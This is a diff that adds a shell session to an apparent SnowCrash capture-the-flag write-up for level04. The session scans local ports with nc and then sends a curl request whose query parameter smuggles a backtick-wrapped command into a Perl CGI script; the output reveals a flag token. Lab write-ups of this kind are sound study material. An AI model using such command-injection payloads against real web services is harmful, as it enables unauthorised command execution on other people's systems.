@@ -1,5 +1,14 @@
 # Abstract
 
+```shell
+level04@SnowCrash:~$ nc -zv localhost 1-10000 2>&1 | grep "succeeded"
+Connection to localhost 80 port [tcp/http] succeeded!
+Connection to localhost 4242 port [tcp/*] succeeded!
+Connection to localhost 4646 port [tcp/*] succeeded!
+Connection to localhost 4747 port [tcp/*] succeeded!
+level04@SnowCrash:~$ curl http://localhost:4747/level04.pl?x="\`getflag\`"
+Check flag.Here is your token : ne2searoevaevoem4ov4ar8ap
+```
 
 ***
 
